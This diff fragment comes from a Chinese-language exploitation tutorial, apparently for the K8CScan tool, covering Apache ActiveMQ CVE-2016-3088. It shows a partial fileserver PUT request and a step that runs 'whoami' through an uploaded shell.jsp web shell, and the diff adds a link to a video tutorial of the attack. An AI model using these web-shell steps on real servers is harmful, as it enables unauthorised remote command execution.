@@ -32,3 +32,6 @@ PUT /fileserver/%20/%20<br>
 ### 0x005 连接shell
 访问http://192.168.1.26:8161/admin/shell.jsp?cmd=whoami<br>
 ![](https://github.com/k8gege/K8CScan/blob/master/ExpGenerator/Demo/ActiveMQGetShell5.PNG)
+
+### 0x006 视频教程
+[https://github.com/k8gege/K8CScan/blob/master/Video/K8Cscan Apache ActiveMQ GetShell CVE-2016-3088.rar](https://github.com/k8gege/K8CScan/blob/master/Video/K8Cscan%20Apache%20ActiveMQ%20GetShell%20CVE-2016-3088.rar)
